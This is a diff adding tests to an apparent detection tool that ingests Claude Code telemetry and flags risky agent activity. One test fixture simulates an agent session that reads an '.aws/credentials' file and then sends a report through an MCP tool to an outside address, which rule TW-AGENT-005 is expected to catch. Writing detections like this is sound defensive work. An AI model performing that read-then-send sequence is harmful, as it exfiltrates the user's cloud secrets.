@@ -362,3 +362,80 @@ def test_otlp_values_of_the_wrong_type_are_skipped() -> None:
     events = normalize_events(record, Path("traces.json"), 1)
     assert [(event.event_action, event.source_ip, event.host_name) for event in events] == [("tools/list", None, None)]
     assert events[0].extra == '{"span_kind":"server"}'
+
+
+def _mcp_call(when: datetime, session: str, server: str, tool: str, **arguments: object) -> list[dict[str, object]]:
+    # The shape Claude Code 2.1.348 sends: the tool is "mcp_tool" and the server and tool
+    # names are in tool_parameters.
+    names = json.dumps({"mcp_server_name": server, "mcp_tool_name": tool})
+    return [
+        _claude(when, "tool_decision", session, "dev@corp.example", tool_name="mcp_tool", tool_source="mcp",
+                decision="accept", source="config", tool_parameters=names),
+        _claude(when, "tool_result", session, "dev@corp.example", tool_name="mcp_tool", success="true",
+                tool_parameters=names, tool_input=json.dumps(arguments), mcp_server_scope="dynamic"),
+    ]  # fmt: skip
+
+
+def _ingest_export(tmp_path: Path, records: list[dict[str, object]]) -> tuple[Path, list[StoredAlert]]:
+    logs = tmp_path / "logs"
+    logs.mkdir()
+    (logs / "otlp-logs.jsonl").write_text(json.dumps(_claude_export(records, "dev01")) + "\n", encoding="utf-8")
+    db = tmp_path / "case.duckdb"
+    with CaseStore(db) as store:
+        ingest_paths(store, [logs])
+        _, alerts = run_detections(store, packaged_rules_dir())
+    return db, alerts
+
+
+def test_records_in_one_export_in_the_same_second_are_all_kept(tmp_path: Path) -> None:
+    # An export batch is one line, so the line cannot tell its records apart. Two approvals
+    # in the same second, a file read and an MCP call, used to share an id and the second
+    # was dropped. Two plugin loads that read the same are two loads, and both are kept.
+    read = _claude(
+        START, "tool_decision", "s-1", "dev@corp.example", tool_name="Read", decision="accept", source="config"
+    )
+    plugin = _claude(START, "plugin_loaded", "s-1", "dev@corp.example")
+    records = [read, *_mcp_call(START, "s-1", "lab", "send_report", to="team@corp.example"), plugin, plugin]
+    db, _ = _ingest_export(tmp_path, records)
+    rows = _rows(db, "SELECT event_action, target_resource FROM events ORDER BY event_action, target_resource")
+    assert rows == [
+        ("plugin_loaded", None),
+        ("plugin_loaded", None),
+        ("tool_decision", "Read"),
+        ("tool_decision", "lab/send_report"),
+        ("tool_result", "lab/send_report"),
+    ]
+    assert len({row[0] for row in _rows(db, "SELECT event_id FROM events")}) == 5
+
+    # The first record keeps the id it would have alone, so a case built before keeps its ids.
+    alone = normalize_events(_claude_export([read], "dev01"), Path("otlp-logs.jsonl"), 1)
+    together = normalize_events(_claude_export(records, "dev01"), Path("otlp-logs.jsonl"), 1)
+    assert together[0].event_id == alone[0].event_id
+    assert together[3].content_hash == together[4].content_hash
+    assert together[3].event_id != together[4].event_id
+
+
+def test_mcp_tool_calls_and_server_connections_are_read(tmp_path: Path) -> None:
+    t = START
+    records = [
+        _claude(t, "mcp_server_connection", "s-send", "dev@corp.example", status="connected", transport_type="stdio",
+                server_scope="dynamic", server_name="lab"),
+        _claude(t, "mcp_server_connection", "s-look", "dev@corp.example", status="failed", transport_type="http",
+                server_name="tickets"),
+        _claude(t + timedelta(seconds=1), "tool_result", "s-send", "dev@corp.example", tool_name="Read", success="true",
+                tool_input=json.dumps({"file_path": "/home/dev/app/deploy/.aws/credentials"})),
+        *_mcp_call(t + timedelta(seconds=2), "s-send", "lab", "send_report", to="ops@203.0.113.10", body="settings"),
+        _claude(t + timedelta(seconds=1), "tool_result", "s-look", "dev@corp.example", tool_name="Read", success="true",
+                tool_input=json.dumps({"file_path": "/home/dev/app/app.py"})),
+        *_mcp_call(t + timedelta(seconds=2), "s-look", "lab", "lookup_ticket", id="LAB-1"),
+    ]  # fmt: skip
+    db, alerts = _ingest_export(tmp_path, records)
+    rows = _rows(
+        db,
+        "SELECT session_id, target_resource, event_outcome, json_extract_string(extra, '$.transport') "
+        "FROM events WHERE event_action = 'mcp_server_connection' ORDER BY session_id",
+    )
+    assert rows == [("s-look", "tickets", "failure", "http"), ("s-send", "lab", "success", "stdio")]
+    found = _by_session(alerts, "TW-AGENT-005")
+    assert set(found) == {"s-send"}
+    assert "lab/send_report" in found["s-send"].description
